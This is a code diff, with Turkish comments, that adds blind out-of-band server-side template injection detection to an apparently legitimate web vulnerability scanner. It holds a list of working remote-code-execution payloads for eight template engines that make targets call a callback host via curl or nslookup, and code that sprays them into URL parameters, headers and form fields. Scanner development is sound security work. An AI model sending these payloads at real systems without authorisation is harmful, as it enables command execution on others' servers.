@@ -224,6 +224,27 @@ class SSTIScanner(BaseScanner):
         "X-Original-URL",
     ]
 
+    # --- Kör (yansımasız) OOB tespiti -------------------------------------
+    # Şablon-motoruna özgü RCE yükleri bir DNS/HTTP geri çağrısı tetikler. Yansıma
+    # oracle'ı (tier1-3) kör açıkları kaçırır; bu, OAST callback'iyle onaylar.
+    # ``HOST`` çalışma anında ``<token>.<oast-domain>`` ile değiştirilir.
+    _OOB_TEMPLATES: List[Tuple[str, str]] = [
+        ("Jinja2",     "{{cycler.__init__.__globals__.os.popen('curl -s http://HOST/').read()}}"),
+        ("Jinja2",     "{{cycler.__init__.__globals__.os.popen('nslookup HOST').read()}}"),
+        ("Jinja2",     "{{config.__class__.__init__.__globals__['os'].popen('curl -s http://HOST/').read()}}"),
+        ("Mako",       "${__import__('os').popen('curl -s http://HOST/').read()}"),
+        ("Twig",       "{{['curl -s http://HOST/']|map('system')|join}}"),
+        ("Twig",       "{{['nslookup HOST']|filter('system')}}"),
+        ("Smarty",     "{system('curl -s http://HOST/')}"),
+        ("Freemarker", '<#assign ex="freemarker.template.utility.Execute"?new()>${ex("curl -s http://HOST/")}'),
+        ("Velocity",   '#set($e="e")$e.getClass().forName("java.lang.Runtime")'
+                       '.getMethod("getRuntime",null).invoke(null,null).exec("curl -s http://HOST/")'),
+        ("ERB",        "<%= `curl -s http://HOST/` %>"),
+        ("Thymeleaf",  "__${T(java.lang.Runtime).getRuntime().exec('curl -s http://HOST/')}__::.x"),
+    ]
+    # Kör-OOB turunun atabileceği en fazla istek (motor×nokta patlamasını sınırla).
+    _OOB_MAX_REQUESTS: int = 150
+
     # Total scan budget in seconds — leave margin before the 300s phase watchdog
     _SCAN_BUDGET_S: float = 240.0
     # Form varken URL/başlık/JSON turunun kullanabileceği en fazla bütçe payı. Kalan
@@ -272,6 +293,11 @@ class SSTIScanner(BaseScanner):
             inputs = form.get("inputs") or []
             self._scan_form(action, method, inputs,
                             form=form if form.get("source") == "spa_submit_capture" else None)
+
+        # --- Kör (yansımasız) OOB turu: OAST domain varsa motor-özgü RCE
+        #     yükleriyle DNS/HTTP geri çağrısı tetikle (finalize raporlar) ----
+        if _time.monotonic() < deadline:
+            self._scan_blind_oob(endpoints, forms, deadline=deadline)
 
         # --- Adım 5: Auto-exploit on confirmed SSTI findings -------------
         if _time.monotonic() < deadline:
@@ -899,6 +925,97 @@ class SSTIScanner(BaseScanner):
 
     def _build_url(self, parsed, params: Dict) -> str:
         return urlunparse(parsed._replace(query=urlencode(params)))
+
+    # -------------------------------------------------------------------------
+    # Kör (yansımasız) OOB tespiti
+    # -------------------------------------------------------------------------
+    def _get_oast_domain(self) -> Optional[str]:
+        """Canlı OAST domain (global poller istemci cfg → results). Yoksa None."""
+        try:
+            from websecure.core.oast import get_oast_poller
+            poller = get_oast_poller()
+            if poller:
+                client = getattr(poller, "_client", None)
+                cfg = getattr(client, "cfg", None)
+                domain = getattr(cfg, "root_domain", None) or getattr(cfg, "dns_domain", None)
+                if domain:
+                    return domain
+        except Exception as exc:
+            _logger.debug("[SSTI OOB] OAST domain çözümü başarısız: %r", exc)
+        return (self.results or {}).get("oast_domain")
+
+    @staticmethod
+    def _oob_host(domain: str) -> str:
+        tok = "".join(_random.choices("abcdefghijklmnopqrstuvwxyz0123456789", k=8))
+        return f"{tok}.{domain}"
+
+    def _scan_blind_oob(self, endpoints: List[str], forms: List[Dict],
+                        deadline: Optional[float] = None) -> None:
+        """Kör SSTI: motor-özgü RCE yükleri OOB (curl/nslookup) geri çağrısı tetikler.
+        Callback'ler finalize'da ``run_oast_verification`` ile "oast" kovasına yazılır.
+        OAST domain YOKKEN sessizce atlanır: callback'i göremediğimiz bir kanala
+        körlemesine istek atmak onaylanamaz ve hedefi 3. tarafa sızdırır (cmdi ilkesi)."""
+        domain = self._get_oast_domain()
+        if not domain:
+            _logger.debug("[SSTI OOB] OAST domain yapılandırılmadı — kör OOB atlandı")
+            return
+        sent = 0
+
+        def _over() -> bool:
+            return ((deadline is not None and _time.monotonic() > deadline)
+                    or sent >= self._OOB_MAX_REQUESTS)
+
+        for url in endpoints:
+            if _over():
+                break
+            parsed = urlparse(url)
+            params = parse_qsl(parsed.query)
+            for pname, _pv in params:
+                if _over():
+                    break
+                host = self._oob_host(domain)
+                for _eng, tmpl in self._OOB_TEMPLATES:
+                    if _over():
+                        break
+                    pl = tmpl.replace("HOST", host)
+                    newq = [(p, pl if p == pname else v) for p, v in params]
+                    self._get(self._build_url(parsed, dict(newq)))
+                    sent += 1
+            for hname in self._INJECTION_HEADERS[:3]:
+                if _over():
+                    break
+                host = self._oob_host(domain)
+                for _eng, tmpl in self._OOB_TEMPLATES:
+                    if _over():
+                        break
+                    self._request_with_header(url, hname, tmpl.replace("HOST", host))
+                    sent += 1
+
+        for form in forms:
+            if _over():
+                break
+            action = form.get("action") or (endpoints[0] if endpoints else "")
+            method = (form.get("method") or "GET").upper()
+            inputs = [i for i in (form.get("inputs") or []) if isinstance(i, dict)]
+            all_names = [str(i.get("name") or "") for i in inputs if str(i.get("name") or "")]
+            text_names = [str(i.get("name") or "") for i in inputs
+                          if str(i.get("type") or "text").lower()
+                          in ("text", "search", "textarea", "", "email", "url")
+                          and str(i.get("name") or "")]
+            for tname in text_names:
+                if _over():
+                    break
+                host = self._oob_host(domain)
+                for _eng, tmpl in self._OOB_TEMPLATES:
+                    if _over():
+                        break
+                    pl = tmpl.replace("HOST", host)
+                    data = {n: (pl if n == tname else "x") for n in all_names}
+                    self._submit_form(action, method, data)
+                    sent += 1
+
+        _logger.info("[SSTI OOB] %d kör-OOB yük gönderildi (domain=%s) — "
+                     "callback'ler finalize'da raporlanır", sent, domain)
 
     def _emit_finding(self, url: str, param: str, payload: str, evidence: str,
                       engine: Optional[str], poc: Optional[str],
